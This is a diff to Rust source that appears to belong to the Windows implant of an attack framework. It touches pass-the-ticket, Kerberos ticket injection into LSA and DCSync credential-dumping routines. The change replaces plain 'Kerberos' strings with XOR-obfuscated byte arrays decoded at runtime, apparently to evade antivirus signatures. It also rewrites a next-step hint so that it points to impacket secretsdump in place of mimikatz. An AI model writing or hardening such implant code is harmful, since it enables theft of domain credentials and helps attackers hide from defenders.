@@ -1022,8 +1022,7 @@ fn cred_ptt(v: &serde_json::Value) -> TaskOutput {
     }
 
     // LSA_STRING for package name: { Length: u16, MaximumLength: u16, Buffer: *mut u8 }
-    // "Kerberos\0" (no null for LSA_STRING — it uses length fields)
-    let pkg_name = b"Kerberos";
+    let pkg_name = crate::obfs::dec(&[0x11,0x3F,0x28,0x38,0x3F,0x28,0x35,0x29]);
     let mut lsa_str = [0u8; 16]; // Length(2) + MaxLen(2) + pad(4) + Buffer(8)
     unsafe {
         *(lsa_str.as_mut_ptr() as *mut u16)        = pkg_name.len() as u16;
@@ -1161,7 +1160,7 @@ fn lsa_inject_ticket(kirbi: &[u8], luid_low: u32, luid_high: i32) -> Result<(), 
     if unsafe { fn_connect(&mut lsa_hdl) } != 0 {
         return Err("lsa_inject: LsaConnectUntrusted failed".into());
     }
-    let pkg_name = b"Kerberos";
+    let pkg_name = crate::obfs::dec(&[0x11,0x3F,0x28,0x38,0x3F,0x28,0x35,0x29]);
     let mut lsa_str = [0u8; 16];
     unsafe {
         *(lsa_str.as_mut_ptr() as *mut u16)        = pkg_name.len() as u16;
@@ -1486,7 +1485,7 @@ fn lsa_privileged_inject_ticket(kirbi: &[u8], luid_low: u32, luid_high: i32) -> 
         return Err(format!("lsa_priv: LsaRegisterLogonProcess: {reg_st:#x}"));
     }
 
-    let pkg_name = b"Kerberos";
+    let pkg_name = crate::obfs::dec(&[0x11,0x3F,0x28,0x38,0x3F,0x28,0x35,0x29]);
     let mut pkg_str = [0u8; 16];
     unsafe {
         *(pkg_str.as_mut_ptr()            as *mut u16)       = pkg_name.len() as u16;
@@ -3031,7 +3030,7 @@ fn cred_dcsync(v: &serde_json::Value) -> TaskOutput {
         "drsuapi_reachable":  drsuapi_reachable,
         "dcsync_capable":     is_da && drsuapi_reachable,
         "next_step": if is_da && drsuapi_reachable {
-            "DCSync capable — run: lsadump::dcsync /domain:<domain> /user:<user>"
+            "DCSync capable — use impacket secretsdump or equivalent"
         } else {
             "Insufficient rights or not domain-joined — escalate to Domain Admin first"
         }
